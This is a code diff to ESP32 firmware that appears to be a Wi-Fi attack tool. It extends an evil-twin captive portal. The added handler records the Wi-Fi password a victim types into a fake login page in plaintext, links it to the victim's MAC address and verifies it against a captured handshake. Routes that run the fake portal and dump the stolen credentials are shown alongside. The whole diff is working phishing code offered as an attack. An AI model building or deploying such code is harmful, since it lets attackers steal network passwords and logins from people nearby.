@@ -81,6 +81,18 @@ static void ok(AsyncWebServerRequest* r, bool good = true) {
   r->send(200, "application/json", good ? "{\"ok\":true}" : "{\"ok\":false}");
 }
 
+// Map a captive-portal client's IP back to its station MAC (for evil-twin evidence).
+static String stationMacForIp(const IPAddress& ip) {
+  wifi_sta_list_t wl;
+  wifi_sta_mac_ip_list_t ml;
+  if (esp_wifi_ap_get_sta_list(&wl) == ESP_OK &&
+      esp_wifi_ap_get_sta_list_with_ip(&wl, &ml) == ESP_OK) {
+    for (int i = 0; i < ml.num; i++)
+      if (ml.sta[i].ip.addr == (uint32_t)ip) return macToStr(ml.sta[i].mac);
+  }
+  return String("00:00:00:00:00:00");
+}
+
 static void setupRoutes() {
   // ---- panel ----
   server.on("/panel", HTTP_GET, [](AsyncWebServerRequest* r){ r->send(200,"text/html",INDEX_HTML); });
@@ -134,14 +146,16 @@ static void setupRoutes() {
   server.on("/api/portal/stop", HTTP_GET, [](AsyncWebServerRequest* r){ portalStop(); ok(r); });
   server.on("/api/portal/creds", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, portalCredsJson()); });
   server.on("/api/portal/clear", HTTP_GET, [](AsyncWebServerRequest* r){ portalClearCreds(); ok(r); });
-  // victim submits the standalone fake login form here (evil-twin uses WPA2
-  // handshake capture instead, so no web form is involved there)
+  // Victim submits the captive-portal page here. During an evil-twin run the
+  // typed Wi-Fi password is harvested in PLAINTEXT (and verified against the
+  // captured real-AP handshake); otherwise it is a standalone portal capture.
   server.on("/portal/submit", HTTP_POST, [](AsyncWebServerRequest* r){
     String u = r->hasParam("u", true) ? r->getParam("u", true)->value() : "";
     String p = r->hasParam("p", true) ? r->getParam("p", true)->value() : "";
     String ua = r->hasHeader("User-Agent") ? r->getHeader("User-Agent")->value() : "";
     IPAddress vip = r->client()->remoteIP();
-    portalCapture(vip.toString(), u, p, ua);
+    if (etPhase() != ET_IDLE) etHarvest(stationMacForIp(vip), p);
+    else                      portalCapture(vip.toString(), u, p, ua);
     r->send(200, "text/html", portalDoneHtml());
   });
 
